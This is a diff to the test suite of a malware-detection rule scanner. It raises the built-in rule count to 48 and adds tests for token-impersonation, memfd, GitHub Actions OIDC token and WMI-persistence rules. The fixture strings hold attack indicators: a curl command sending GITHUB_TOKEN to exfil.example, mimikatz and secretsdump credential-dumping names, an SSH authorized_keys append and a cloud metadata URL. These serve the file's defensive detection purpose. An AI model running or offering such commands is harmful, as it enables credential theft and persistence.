@@ -181,7 +181,7 @@ test "fuzz_adversarial_bytes_never_panic" (seed: u64, mut random: std.Tape) {
     }
     let _ = seed
     let rep = scan_bytes_with_rules(buf.view_of(), "fuzz.bin", [])
-    assert(rep.rules_loaded == 44u64)
+    assert(rep.rules_loaded == 48u64)
     let _ = emit_json(rep)
     let txt = std.text.from_utf8_lossy(buf.view_of())
     let _ = parse_hex_pattern(txt)
@@ -211,7 +211,7 @@ test "v0.2.0 rules kerberos, secret redaction, c2, tasks, containers, amsi, macr
 test "v0.3.0 rules, boolean conditions, and entropy heuristic" {
     let s = std.bytes.of_str("\\\\.\\pipe\\msagent_1234 SharpHound.exe sekurlsa::logonpasswords secretsdump.py DemonInit bpf_probe_write_user http://169.254.169.254/latest/meta-data/ echo k >> ~/.ssh/authorized_keys")
     let r = scan_bytes_with_rules(s.view_of(), "ops.bin", [])
-    assert(r.rules_loaded == 44u64)
+    assert(r.rules_loaded == 48u64)
     assert(has_rule(r, "BYARA-025"))
     assert(has_rule(r, "BYARA-026"))
     assert(has_rule(r, "BYARA-027"))
@@ -249,7 +249,7 @@ test "v0.3.0 rules, boolean conditions, and entropy heuristic" {
 test "v0.4.0 sliver, anti-analysis, ci secret exfil, and k8s token rules" {
     let payload = std.bytes.of_str("sliverpb.Register\nVBoxGuest SbieDll.dll\ncurl -d $$GITHUB_TOKEN https://exfil.example\n/var/run/secrets/kubernetes.io/serviceaccount/token\n")
     let r = scan_bytes_with_rules(payload.view_of(), "drop.bin", [])
-    assert(r.rules_loaded == 44u64)
+    assert(r.rules_loaded == 48u64)
     assert(has_rule(r, "BYARA-033"))
     assert(has_rule(r, "BYARA-034"))
     assert(has_rule(r, "BYARA-035"))
@@ -270,7 +270,7 @@ test "v0.5.0 BYARA-037..040 detect preload hijack, agent creds, DYLD injection, 
     assert ids.contains("BYARA-038")
     assert ids.contains("BYARA-039")
     assert ids.contains("BYARA-040")
-    assert builtin_yara_rules().len() == 44u64
+    assert builtin_yara_rules().len() == 48u64
 
     // Single AI agent filename alone must NOT fire BYARA-038 (requires 2 of 3)
     let single = std.bytes.of_str("docs reference .claude.json only\n")
@@ -293,7 +293,7 @@ Login Data key4.db
     assert ids.contains("BYARA-042")
     assert ids.contains("BYARA-043")
     assert ids.contains("BYARA-044")
-    assert builtin_yara_rules().len() == 44u64
+    assert builtin_yara_rules().len() == 48u64
 
     // Single marker alone must NOT trigger 2-of-3 / 2-of-4 rules
     let single = std.bytes.of_str("COR_PROFILER only
@@ -303,4 +303,28 @@ Local State only
     let hit41 = for m in rs.matches { if m.rule_id == "BYARA-041" { break true } } else { false }
     let hit44 = for m in rs.matches { if m.rule_id == "BYARA-044" { break true } } else { false }
     assert !hit41 && !hit44
+}
+
+test "v0.7.0 BYARA-045..048 detect token impersonation, io_uring/memfd, GHA OIDC tokens, and WMI persistence" {
+    let sample = std.bytes.of_str("ImpersonateNamedPipeClient SeImpersonatePrivilege
+memfd_create fexecve
+ACTIONS_ID_TOKEN_REQUEST_TOKEN ACTIONS_RUNTIME_TOKEN
+__EventFilter CommandLineEventConsumer
+")
+    let rep = scan_bytes_with_rules(sample.view_of(), "v070.bin", [])
+    let ids: Vec<str> = []
+    for m in rep.matches { ids.push(m.rule_id.clone()) }
+    assert ids.contains("BYARA-045")
+    assert ids.contains("BYARA-046")
+    assert ids.contains("BYARA-047")
+    assert ids.contains("BYARA-048")
+    assert builtin_yara_rules().len() == 48u64
+
+    let single = std.bytes.of_str("memfd_create only
+__EventFilter only
+")
+    let rs = scan_bytes_with_rules(single.view_of(), "benign.txt", [])
+    let hit46 = for m in rs.matches { if m.rule_id == "BYARA-046" { break true } } else { false }
+    let hit48 = for m in rs.matches { if m.rule_id == "BYARA-048" { break true } } else { false }
+    assert !hit46 && !hit48
 }
